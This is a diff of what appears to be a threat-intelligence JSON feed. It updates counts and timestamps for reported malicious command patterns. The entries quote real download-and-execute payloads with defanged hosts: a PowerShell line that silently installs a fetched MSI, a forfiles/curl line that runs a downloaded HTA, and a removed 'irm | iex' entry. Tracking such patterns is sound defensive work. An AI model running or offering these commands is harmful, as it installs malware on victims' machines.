@@ -823,9 +823,9 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 25,
+    "ReportCount": 26,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-15T06:53:32.283000+00:00",
+    "LastSeen": "2026-12-15T18:32:58.251000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -851,7 +851,8 @@
       "cmxo12aay15230oml4gtbjv9s",
       "cmxo4h17m15he0omlct1dlqay",
       "cmxo4jjhc15i40omlal9rmes4",
-      "cmxoci1gm16qc0omlreuhy30r"
+      "cmxoci1gm16qc0omlreuhy30r",
+      "cmxp1hikr17rm0omlt3z93gjd"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
@@ -1465,19 +1466,6 @@
     ],
     "PayloadExamples": [
       "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
-    ]
-  },
-  {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T18:06:29.509000+00:00",
-    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
-    "ReportIds": [
-      "cmxf0gi2k00550omlgnmi6nag"
-    ],
-    "PayloadExamples": [
-      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
     ]
   },
   {
